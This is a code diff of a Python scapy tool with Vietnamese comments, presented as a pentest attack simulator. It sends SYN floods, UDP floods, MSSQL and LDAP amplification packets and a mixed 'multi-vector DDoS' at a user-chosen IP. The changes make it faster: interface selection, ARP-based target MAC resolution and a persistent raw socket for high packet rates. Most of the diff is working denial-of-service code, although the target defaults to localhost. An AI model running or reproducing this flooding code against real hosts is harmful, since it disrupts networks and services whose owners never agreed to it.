@@ -1,9 +1,8 @@
 import time
 import random
 import sys
-# Thay đổi quan trọng: Nhập thêm Ether, send (L3 Loopback) và sendp (gửi ở Tầng 2 LAN)
-from scapy.sendrecv import send, sendp
-from scapy.layers.l2 import Ether
+from scapy.all import send, sendp, srp1, get_working_ifaces, getmacbyip, conf
+from scapy.layers.l2 import Ether, ARP
 from scapy.layers.inet import IP, TCP, UDP
 from scapy.packet import Raw
 from colorama import init, Fore, Style
@@ -11,24 +10,111 @@ from colorama import init, Fore, Style
 init(autoreset=True)
 
 print(Fore.RED + Style.BRIGHT + "=" * 65)
-print(Fore.RED + Style.BRIGHT + " HỆ THỐNG GIẢ LẬP TẤN CÔNG (PENTEST ENGINE - L2/L3) ")
+print(Fore.RED + Style.BRIGHT + " HỆ THỐNG GIẢ LẬP TẤN CÔNG (PENTEST ENGINE - HIGH SPEED L2/L3) ")
 print(Fore.RED + Style.BRIGHT + "=" * 65)
 
-TARGET_IP = input(Fore.CYAN + "[?] Nhập IP Mục tiêu (Mặc định 127.0.0.1 hoặc IP LAN): ").strip()
+TARGET_IP = input(Fore.CYAN + "[?] Nhập IP Mục tiêu (Máy phòng thủ - Mặc định 127.0.0.1): ").strip()
 if not TARGET_IP:
     TARGET_IP = "127.0.0.1"
 
 TARGET_PORT = 80
 PACKET_COUNT = 1000
 
+LOCAL_IPS = {getattr(i, 'ip', '') for i in get_working_ifaces() if getattr(i, 'ip', '')}
+IS_LOCAL_TARGET = TARGET_IP in ["127.0.0.1", "localhost"] or TARGET_IP in LOCAL_IPS
 
-def dispatch_packet(ip_packet, target_ip):
-    # Nếu bắn vào Loopback (127.0.0.1) thì dùng send (L3), nếu bắn qua LAN thì bọc Ether broadcast (L2)
-    if target_ip == "127.0.0.1" or target_ip == "localhost":
-        send(ip_packet, verbose=False)
+
+def select_outbound_iface(target_ip):
+    if IS_LOCAL_TARGET:
+        if target_ip not in ["127.0.0.1", "localhost"]:
+            print(Fore.YELLOW + f"[*] Phát hiện IP mục tiêu ({target_ip}) chính là máy hiện tại -> Tự động chuyển sang kênh Local Loopback (L3)!")
+        return None
+
+    ifaces = get_working_ifaces()
+    if not ifaces:
+        return None
+
+    # Tự động tìm card mạng cùng dải IP với mục tiêu (ví dụ 192.168.1.x)
+    target_prefix = ".".join(target_ip.split(".")[:3]) + "."
+    auto_idx = 0
+    print(Fore.YELLOW + "\nDANH SÁCH CARD MẠNG ĐỂ PHÁT TÁN GÓI TIN:")
+    for idx, iface in enumerate(ifaces, start=1):
+        ip_addr = getattr(iface, 'ip', '') or 'N/A'
+        marker = ""
+        if ip_addr.startswith(target_prefix):
+            auto_idx = idx
+            marker = Fore.GREEN + " <-- [Cùng mạng với Mục tiêu - Khuyên dùng]" + Fore.RESET
+        print(f"  [{idx}] {iface.description} (IP: {ip_addr}){marker}")
+
+    default_hint = auto_idx if auto_idx > 0 else 1
+    choice = input(Fore.CYAN + f"[?] Chọn card mạng bắn gói tin (1-{len(ifaces)}, Mặc định = {default_hint}): ").strip()
+    if choice.isdigit() and 1 <= int(choice) <= len(ifaces):
+        selected = ifaces[int(choice) - 1]
     else:
-        frame = Ether(dst="ff:ff:ff:ff:ff:ff") / ip_packet
-        sendp(frame, verbose=False)
+        selected = ifaces[default_hint - 1]
+
+    print(Fore.GREEN + f"[+] Đã khóa nòng bắn qua card: {selected.description} (IP: {getattr(selected, 'ip', 'N/A')})")
+    return selected
+
+
+def resolve_target_mac(target_ip, outbound_iface):
+    if IS_LOCAL_TARGET or outbound_iface is None:
+        return "ff:ff:ff:ff:ff:ff"
+    print(Fore.CYAN + f"[*] Đang phân giải địa chỉ MAC của mục tiêu {target_ip} trên card đã chọn...")
+    try:
+        # Ưu tiên bắn gói ARP trực tiếp trên đúng card mạng OUTBOUND_IFACE đã chọn
+        ans = srp1(
+            Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=target_ip),
+            iface=outbound_iface,
+            timeout=1.5,
+            verbose=False
+        )
+        if ans and ans.haslayer(ARP):
+            mac = ans[ARP].hwsrc
+            if mac and mac != "00:00:00:00:00:00":
+                print(Fore.GREEN + f"[+] Đã lấy được Unicast MAC mục tiêu: {mac} (Tốc độ truyền tối đa!)")
+                return mac
+    except Exception:
+        pass
+    try:
+        mac = getmacbyip(target_ip)
+        if mac and mac != "00:00:00:00:00:00":
+            print(Fore.GREEN + f"[+] Đã lấy được Unicast MAC mục tiêu: {mac} (Tốc độ truyền tối đa!)")
+            return mac
+    except Exception:
+        pass
+    print(Fore.YELLOW + "[!] Không lấy được ARP MAC, chuyển sang chế độ Broadcast MAC (ff:ff:ff:ff:ff:ff).")
+    return "ff:ff:ff:ff:ff:ff"
+
+
+OUTBOUND_IFACE = select_outbound_iface(TARGET_IP)
+TARGET_MAC = resolve_target_mac(TARGET_IP, OUTBOUND_IFACE)
+
+
+def open_fast_socket():
+    """Mở sẵn 1 kết nối Socket Npcap duy nhất cho cả đợt bắn 1.000 gói (nhanh gấp 50 lần gọi sendp lẻ tẻ)."""
+    if IS_LOCAL_TARGET or OUTBOUND_IFACE is None:
+        return conf.L3socket(), False
+    return conf.L2socket(iface=OUTBOUND_IFACE), True
+
+
+def dispatch_batch(packet_builder_fn, target_ip, count, label):
+    effective_dst = "127.0.0.1" if IS_LOCAL_TARGET else target_ip
+    t0 = time.time()
+    sock, is_l2 = open_fast_socket()
+    try:
+        for i in range(count):
+            ip_pkt = packet_builder_fn(effective_dst)
+            if is_l2:
+                sock.send(Ether(dst=TARGET_MAC) / ip_pkt)
+            else:
+                sock.send(ip_pkt)
+            if (i + 1) % 200 == 0:
+                print(f"  -> Đã gửi {i + 1}/{count} gói {label}...")
+    finally:
+        sock.close()
+    elapsed = max(time.time() - t0, 0.001)
+    print(Fore.GREEN + f"[+] Đã bắn xong {count} gói {label} trong {elapsed:.2f}s ({int(count / elapsed)} gói/giây)!")
 
 
 def build_syn_packet(target_ip):
@@ -73,38 +159,27 @@ def build_ldap_packet(target_ip):
 
 def syn_flood(target_ip, count):
     print(Fore.RED + f"\n[*] Khai hỏa SYN FLOOD vào {target_ip}...")
-    for i in range(count):
-        dispatch_packet(build_syn_packet(target_ip), target_ip)
-        if i % 100 == 0:
-            print(f"  -> Đã gửi {i} gói SYN...")
+    dispatch_batch(build_syn_packet, target_ip, count, "SYN")
 
 
 def udp_flood(target_ip, count):
     print(Fore.RED + f"\n[*] Khai hỏa UDP FLOOD vào {target_ip}...")
-    for i in range(count):
-        dispatch_packet(build_udp_packet(target_ip), target_ip)
-        if i % 100 == 0:
-            print(f"  -> Đã gửi {i} gói UDP...")
+    dispatch_batch(build_udp_packet, target_ip, count, "UDP")
 
 
 def mssql_amplification(target_ip, count):
     print(Fore.RED + f"\n[*] Khai hỏa MSSQL AMPLIFICATION vào {target_ip}...")
-    for i in range(count):
-        dispatch_packet(build_mssql_packet(target_ip), target_ip)
-        if i % 100 == 0:
-            print(f"  -> Đã gửi {i} gói MSSQL...")
+    dispatch_batch(build_mssql_packet, target_ip, count, "MSSQL")
 
 
 def ldap_amplification(target_ip, count):
     print(Fore.RED + f"\n[*] Khai hỏa LDAP AMPLIFICATION vào {target_ip}...")
-    for i in range(count):
-        dispatch_packet(build_ldap_packet(target_ip), target_ip)
-        if i % 100 == 0:
-            print(f"  -> Đã gửi {i} gói LDAP...")
+    dispatch_batch(build_ldap_packet, target_ip, count, "LDAP")
 
 
 def multi_vector_attack(target_ip, count):
     print(Fore.MAGENTA + Style.BRIGHT + f"\n[*] KHAI HỎA TỔNG TẤN CÔNG ĐA HƯỚNG (MULTI-VECTOR DDoS) VÀO {target_ip}...")
+    effective_dst = "127.0.0.1" if IS_LOCAL_TARGET else target_ip
     builders = [
         ("SYN FLOOD", build_syn_packet),
         ("UDP FLOOD", build_udp_packet),
@@ -112,18 +187,27 @@ def multi_vector_attack(target_ip, count):
         ("LDAP AMP", build_ldap_packet),
     ]
     stats = {"SYN FLOOD": 0, "UDP FLOOD": 0, "MSSQL AMP": 0, "LDAP AMP": 0}
-
-    for i in range(count):
-        name, builder_fn = random.choice(builders)
-        dispatch_packet(builder_fn(target_ip), target_ip)
-        stats[name] += 1
-        if (i + 1) % 100 == 0:
-            print(
-                Fore.YELLOW + f"  -> Đã bắn {i + 1}/{count} gói hỗn hợp "
-                f"(SYN: {stats['SYN FLOOD']} | UDP: {stats['UDP FLOOD']} | "
-                f"MSSQL: {stats['MSSQL AMP']} | LDAP: {stats['LDAP AMP']})"
-            )
-    print(Fore.GREEN + Style.BRIGHT + "[+] Hoàn tất chiến dịch tấn công đa hướng!")
+    t0 = time.time()
+    sock, is_l2 = open_fast_socket()
+    try:
+        for i in range(count):
+            name, builder_fn = random.choice(builders)
+            ip_pkt = builder_fn(effective_dst)
+            if is_l2:
+                sock.send(Ether(dst=TARGET_MAC) / ip_pkt)
+            else:
+                sock.send(ip_pkt)
+            stats[name] += 1
+            if (i + 1) % 200 == 0:
+                print(
+                    Fore.YELLOW + f"  -> Đã bắn {i + 1}/{count} gói hỗn hợp "
+                    f"(SYN: {stats['SYN FLOOD']} | UDP: {stats['UDP FLOOD']} | "
+                    f"MSSQL: {stats['MSSQL AMP']} | LDAP: {stats['LDAP AMP']})"
+                )
+    finally:
+        sock.close()
+    elapsed = max(time.time() - t0, 0.001)
+    print(Fore.GREEN + Style.BRIGHT + f"[+] Hoàn tất chiến dịch tấn công đa hướng trong {elapsed:.2f}s ({int(count / elapsed)} gói/giây)!")
 
 
 while True:
